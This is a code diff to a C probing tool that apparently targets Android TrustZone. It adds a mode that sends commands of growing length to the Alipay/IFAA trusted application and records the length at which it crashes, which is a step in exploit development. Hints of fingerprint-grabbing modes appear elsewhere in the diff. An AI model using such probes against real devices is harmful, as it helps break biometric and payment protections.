@@ -88,6 +88,7 @@ static int g_ifaa_wide;
 static int g_ifaa_bound;
 static int g_ifaa_bound2;
 static int g_ifaa_crash2;
+static int g_ifaa_bisect;
 static int g_km_probe;
 static int g_net_fd = -1;
 static const char *g_seq;
@@ -4821,6 +4822,46 @@ static void ifaa_crash2_probe(FILE *o)
     }
 }
 
+/* IFAA crash bisect: ascending cmd_len, same handle, stop at the first
+ * oracle failure. Gated by --ifaa-bisect. */
+static void ifaa_bisect_probe(FILE *o)
+{
+    char ln[320];
+    static uint8_t sb[0x900], rb[0x400];
+    static const uint32_t sls[] = {
+        0x700, 0x780, 0x7c0, 0x7e0, 0x7f0, 0x7f8, 0x7fc, 0x7fe, 0x7ff, 0x800
+    };
+    struct QSEECom_handle *h = NULL;
+    int sr = QSEECom_start_app(&h, "/firmware/image", "alipay", 0x1000);
+    snprintf(ln, sizeof(ln), "== ifaab3 start rc=%d h=%p sb_len=%u errno=%d\n",
+             sr, (void *)h, h ? *(uint32_t *)((char *)h + 8) : 0, errno);
+    fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+    if (sr != 0 || !h) return;
+    if (!ifaa_oracle_h(h, o, "baseline")) {
+        snprintf(ln, sizeof(ln), "== ifaab3 baseline FAIL\n");
+        fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2); goto out;
+    }
+    for (size_t i = 0; i < sizeof(sls) / sizeof(sls[0]); i++) {
+        uint32_t sl = sls[i];
+        memset(sb, 0, sizeof(sb)); memset(rb, 0, sizeof(rb));
+        put32(sb, 0, 3); put32(sb, 4, 24); put32(sb, 20, 1);
+        errno = 0; send_alarmed = 0; alarm(8);
+        int rc = QSEECom_send_cmd(h, sb, sl, rb, 8);
+        alarm(0);
+        int good = ifaa_oracle_h(h, o, "post");
+        snprintf(ln, sizeof(ln), "== ifaab3 sl=%#x rc=%d alarm=%d alive=%d first=%08x\n",
+                 sl, rc, send_alarmed, good, *(uint32_t *)rb);
+        fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+        if (!good || send_alarmed) {
+            snprintf(ln, sizeof(ln), "== ifaab3 CRASH at sl=%#x (prev ok)\n", sl);
+            fprintf(o, "%s", ln); net_line(ln); fflush(o); fsync(2);
+            goto out;
+        }
+    }
+out:
+    QSEECom_shutdown_app(&h);
+}
+
 /* TA reachability inventory: start_app/shutdown only, no commands.
  * Gated by --ta-enum. */
 static void ta_enum_probe(FILE *o)
@@ -5446,6 +5487,7 @@ int main(int argc, char **argv) {
         else if (!strcmp(argv[i], "--ifaa-bound")) g_ifaa_bound = 1;
         else if (!strcmp(argv[i], "--ifaa-bound2")) g_ifaa_bound2 = 1;
         else if (!strcmp(argv[i], "--ifaa-crash2")) g_ifaa_crash2 = 1;
+        else if (!strcmp(argv[i], "--ifaa-bisect")) g_ifaa_bisect = 1;
         else if (!strcmp(argv[i], "--km-probe")) g_km_probe = 1;
         else if (!strcmp(argv[i], "--tries") && i + 1 < argc) g_tries = atoi(argv[++i]);
         else if (!strcmp(argv[i], "--hog-mb") && i + 1 < argc) hog_mb = atoi(argv[++i]);
@@ -5548,6 +5590,20 @@ int main(int argc, char **argv) {
         fprintf(fo, "== fpc-realgrab%s uid=%d pid=%d\n",
                 g_fpc_realgrab_loop ? "-loop" : "", getuid(), getpid());
         fpc_realgrab_probe(fo);
+        fclose(fo);
+        sync();
+        return 0;
+    }
+
+    /* Alipay/IFAA crash bisect. */
+    if (g_ifaa_bisect) {
+        char fp[64];
+        snprintf(fp, sizeof(fp), "/data/local/tmp/fpc_inj_%d.txt", getpid());
+        FILE *fo = fopen(fp, "w");
+        if (!fo) return 1;
+        setvbuf(fo, NULL, _IONBF, 0);
+        fprintf(fo, "== ifaa-bisect uid=%d pid=%d\n", getuid(), getpid());
+        ifaa_bisect_probe(fo);
         fclose(fo);
         sync();
         return 0;
